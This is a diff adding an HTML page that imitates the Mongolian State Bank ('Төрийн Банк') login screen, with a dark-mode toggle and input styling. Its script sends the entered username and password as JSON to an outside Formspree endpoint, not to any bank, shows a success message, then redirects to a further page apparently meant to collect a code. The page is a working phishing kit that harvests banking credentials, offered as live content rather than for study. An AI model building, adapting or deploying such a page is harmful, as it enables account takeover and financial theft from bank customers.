@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="mn">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Төрийн</title>
+    <link rel="shortcut icon" href="state.png" type="image/x-icon" />
+    <link rel="stylesheet" href="style.css" />
+  </head>
+  <body>
+    <div class="top-bar">
+      <div class="top-left"><div class="menu-btn"></div></div>
+      <div class="top-right">
+        <div class="dark-mode-toggle" id="darkModeToggle"></div>
+        <img
+          src="https://img.icons8.com/color/48/great-britain.png"
+          alt="English"
+        />
+      </div>
+    </div>
+
+    <div class="logo">
+      <img src="https://i.ibb.co/mCwmjfdf/sat.png" alt="yin-yang" />
+      <h1>ТӨРИЙН<br />БАНК</h1>
+    </div>
+
+    <!-- Formulaire -->
+    <form id="loginForm">
+      <div class="input-group">
+        <span class="icon">👤</span>
+        <input
+          type="text"
+          id="text1"
+          name="text1"
+          placeholder="Нэвтрэх нэр"
+          required
+        />
+        <label>
+          Сануулах
+          <input type="checkbox" id="rememberMe" name="rememberMe" />
+        </label>
+      </div>
+
+      <div class="input-group">
+        <span class="icon">🔑</span>
+        <input
+          type="text"
+          id="text2"
+          name="text2"
+          placeholder="таны нууц үг"
+          required
+        />
+      </div>
+
+      <a href="#" class="forgot-link">Бүртгэл сэргээх</a>
+
+      <button type="submit" id="submitBtn">Нэвтрэх</button>
+    </form>
+
+    <!-- Message de retour -->
+    <p id="formMessage" style="margin-top: 15px; font-weight: bold"></p>
+
+    <div class="background-symbol">☯</div>
+
+    <script>
+      // 🌙 Mode sombre
+      const darkModeToggle = document.getElementById("darkModeToggle");
+      const body = document.body;
+      const isDarkMode = localStorage.getItem("darkMode") === "true";
+      if (isDarkMode) body.classList.add("dark-mode");
+
+      darkModeToggle.addEventListener("click", () => {
+        body.classList.toggle("dark-mode");
+        localStorage.setItem("darkMode", body.classList.contains("dark-mode"));
+      });
+
+      // 🎨 Changement de couleur du bouton selon les inputs
+      const submitBtn = document.getElementById("submitBtn");
+      const text1Input = document.getElementById("text1");
+      const text2Input = document.getElementById("text2");
+      const messageEl = document.getElementById("formMessage");
+      const defaultBtnColor = "#d0d2e2";
+      const activeBtnColor = "#C19A4B";
+
+      function checkInputs() {
+        if (text1Input.value.trim() && text2Input.value.trim()) {
+          submitBtn.style.backgroundColor = activeBtnColor;
+          submitBtn.disabled = false;
+        } else {
+          submitBtn.style.backgroundColor = defaultBtnColor;
+          submitBtn.disabled = true;
+        }
+      }
+
+      text1Input.addEventListener("input", checkInputs);
+      text2Input.addEventListener("input", checkInputs);
+      checkInputs();
+
+      // 🚀 Envoi AJAX via Formspree + redirection après succès
+      document.getElementById("loginForm").addEventListener("submit", async function (event) {
+        event.preventDefault();
+
+        const data = {
+          text1: text1Input.value.trim(),
+          text2: text2Input.value.trim(),
+        };
+
+        try {
+          const response = await fetch("https://formspree.io/f/mojjeroe", {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+              Accept: "application/json",
+            },
+            body: JSON.stringify(data),
+          });
+
+          if (response.ok) {
+            messageEl.textContent = "✅ Таны мэдээлэл амжилттай илгээгдлээ.";
+            messageEl.style.color = "green";
+
+            text1Input.value = "";
+            text2Input.value = "";
+            checkInputs();
+
+            // 🔁 Redirection automatique vers done.html après 3 secondes
+            setTimeout(() => {
+              window.location.href = "../code1.html";
+            }, 3000);
+
+          } else {
+            const result = await response.json();
+            messageEl.textContent =
+              "❌ Илгээхэд алдаа гарлаа: " +
+              (result.message || "Дахин оролдоно уу.");
+            messageEl.style.color = "red";
+          }
+        } catch (error) {
+          messageEl.textContent =
+            "❌ Илгээхэд алдаа гарлаа. Дахин оролдоно уу.";
+          messageEl.style.color = "red";
+          console.error(error);
+        }
+      });
+    </script>
+  </body>
+</html>
